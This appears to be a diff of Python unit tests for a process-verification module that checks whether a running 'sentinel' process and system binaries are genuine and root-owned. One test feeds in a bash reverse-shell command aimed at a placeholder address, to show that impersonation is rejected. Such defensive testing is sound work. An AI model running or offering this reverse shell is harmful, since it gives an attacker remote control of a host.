@@ -187,13 +187,21 @@ class DisfracesTests(unittest.TestCase):
         self.assertFalse(teclado("Xorg", "/home/ana/Xorg", uid=1000))
         self.assertFalse(teclado("Xorg", "/opt/Xorg", modo=0o777))
 
+    def test_un_ejecutable_propio_llamado_grep_no_es_el_del_sistema(self):
+        with mock.patch.object(hostcheck.os, "readlink", return_value="/home/ana/x/grep"):
+            for uid, esperado in ((0, "/home/ana/x/grep"), (1000, "")):
+                with mock.patch.object(hostcheck.os, "stat", return_value=mock.Mock(st_uid=uid, st_mode=0o100755)):
+                    self.assertEqual(hostcheck.programa_protegido("/proc/4242"), esperado)
+
     def test_nombrar_sentinel_no_basta_para_ser_sentinel(self):
-        def es(argv, exe="/usr/bin/python3.10"):
-            with mock.patch("builtins.open", mock.mock_open(read_data=b"\x00".join(argv) + b"\x00")), mock.patch.object(hostcheck.os, "readlink", return_value=exe):
+        def es(argv, exe="/usr/bin/python3.10", uid=0):
+            with mock.patch("builtins.open", mock.mock_open(read_data=b"\x00".join(argv) + b"\x00")), mock.patch.object(hostcheck.os, "readlink", return_value=exe), \
+                 mock.patch.object(hostcheck.os, "stat", return_value=mock.Mock(st_uid=uid, st_mode=0o100755)):
                 return hostcheck.es_sentinel_en_marcha("4242")
         bueno = [b"python3", b"-I", b"-c", hostcheck.LANZADOR, os.fsencode(hostcheck.RAIZ), b"ui"]
         self.assertTrue(es(bueno))
         self.assertFalse(es(bueno, "/bin/bash"))
+        self.assertFalse(es(bueno, "/home/ana/python3", uid=1000))                    # una copia propia no vale
         self.assertFalse(es([b"bash", b"-c", b"bash -i >& /dev/tcp/203.0.113.9/4444 # sentinel"], "/bin/bash"))
         self.assertFalse(es([b"python3", b"-I", b"-c", b"import socket", os.fsencode(hostcheck.RAIZ)]))
         with open(os.path.join(hostcheck.RAIZ, "bin", "sentinel"), "rb") as f:
